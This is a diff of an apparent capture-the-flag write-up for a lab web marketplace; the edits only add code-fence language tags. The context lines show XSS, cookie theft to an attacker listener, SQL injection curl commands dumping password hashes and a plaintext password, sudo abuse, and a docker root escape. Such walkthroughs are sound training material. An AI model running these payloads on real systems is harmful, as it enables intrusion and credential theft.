@@ -31,7 +31,7 @@ nmap -sVC -p22,80,32768 $TARGET -oN service
 ```
 
 **Output**
-```
+```text
 22/tcp    open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
 80/tcp    open  http    nginx 1.19.2
 |_http-server-header: nginx/1.19.2
@@ -51,7 +51,7 @@ feroxbuster -u http://$TARGET -w /usr/share/seclists/Discovery/Web-Content/DirBu
 ```
 
 **Output**
-```
+```text
 200      GET       35l       62w      857c http://10.129.149.204/login
 200      GET       30l       54w      667c http://10.129.149.204/signup
 200      GET       29l       65w      748c http://10.129.149.204/item/1
@@ -64,7 +64,7 @@ At the URL `http://10.129.149.204/new` we can upload something to the marketplac
 It says file upload is disabled for security reasons.
 
 ### We try XSS in the description and Title fields
-```
+```html
 <script>alert('XSS');</script>
 ```
 ### The XSS triggers
@@ -81,18 +81,18 @@ It says file upload is disabled for security reasons.
 
 ### We obtain the cookie
 **Output**
-```
+```text
 10.129.149.204 - - [25/May/2026 14:23:45] "GET /stealcookie=token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VySWQiOjIsInVzZXJuYW1lIjoibWljaGFlbCIsImFkbWluIjp0cnVlLCJpYXQiOjE3Nzk3MTkwMjZ9.LMaFek3tXVJ4hH5MSbKB2i4NPnOFFTD_QzhKiQGQZcs HTTP/1.1" 404 -
 ```
 ### We modify the cookie in our browser, and now we have access to the admin panel
 `http://10.129.149.204/admin`
 
 ### We can see user info. If the page queries the database, we can try SQL injection
-```
+```text
 http://10.129.149.204:32768/adminuser=1%27
 ```
 **Output**
-```
+```text
 error: ER_PARSE_ERROR: You have an error in your SQL syntax; check the manual that corresponds to your MySQL server version for the right syntax to use near ''' at line 1
 ``` 
 ### We triggered the error, now let's exfiltrate data
@@ -109,7 +109,7 @@ curl -G -b "$COOKIE" --data-urlencode "user=-1 UNION SELECT CONCAT('DB: ',databa
 ```
 
 **Output**
-```
+```text
 ID: DB: marketplace | User: marketplace@172.18.0.3 | Version: 8.0.21 <br />
 ```
 
@@ -121,11 +121,11 @@ curl -b "$COOKIE" "http://10.129.149.204:32768/adminuser=-1%20UNION%20SELECT%20G
 curl -b "$COOKIE" "http://10.129.149.204:32768/adminuser=-1%20UNION%20SELECT%20GROUP_CONCAT(CONCAT(username,':',password)),2,3,4%20FROM%20users%20--%20-"
 ```
 **Output**
-```
+```text
 User 2 <br />
           ID: system:$2b$10$83pRYaR/d4ZWJVEex.lxu.Xs1a/TNDBWIUmB4z.R0DT0MSGIGzsgW,michael:$2b$10$yaYKN53QQ6ZvPzHGAlmqiOwGt8DXLAO5u2844yUlvu2EXwQDGf/1q,jake:$2b$10$/DkSlJB4L85SCNhS.IxcfeNpEBn.VkyLvQ2Tk9p2SDsiVcCRb4ukG,user:$2b$10$U0ygojEDHXJZmdIpF98XEeiKlxKTBeZQ/uPVZIgCosh7XFyDkBojK <br />
 ```
-```
+```text
 User	bcrypt Hash
 system	$2b$10$83pRYaR/d4ZWJVEex.lxu.Xs1a/TNDBWIUmB4z.R0DT0MSGIGzsgW
 michael	$2b$10$yaYKN53QQ6ZvPzHGAlmqiOwGt8DXLAO5u2844yUlvu2EXwQDGf/1q
@@ -151,7 +151,7 @@ curl -b "$COOKIE" "http://10.129.149.204:32768/adminuser=-1%20UNION%20SELECT%20G
 curl -b "$COOKIE" "http://10.129.149.204:32768/adminuser=-1%20UNION%20SELECT%20GROUP_CONCAT(CONCAT(id,':',user_from,':',user_to,':',is_read,':',message_content)%20SEPARATOR%20'|'),2,3,4%20FROM%20messages%20--%20-"
 ```
 **Output**
-```
+```text
 "An automated system has detected your SSH password is too weak and needs to be changed. You have been generated a new temporary password. Your new password is: @b_ENXkGYUCAv3zJ"
 ```
 
@@ -171,7 +171,7 @@ cat /opt/backups/backup.sh
 ```
 
 **Output**
-```
+```text
 User jake may run the following commands on the-marketplace:                                
     (michael) NOPASSWD: /opt/backups/backup.sh  
   ______
@@ -216,7 +216,7 @@ whoami
 docker run -v /:/host alpine chroot /host /bin/bash
 ```
 **Explanation**
-```
+```text
 -v /:/host (Volume Mounting): "Mounts" the root directory (the entire file system) of the host machine inside the container into the /host folder. The container can see and modify all files on the real system.
 
 chroot /host (Change Root): Changes the root of the file system for the running process. Basically, it tricks the process inside the container into thinking that the /host folder (which is the host system) is its new  /.
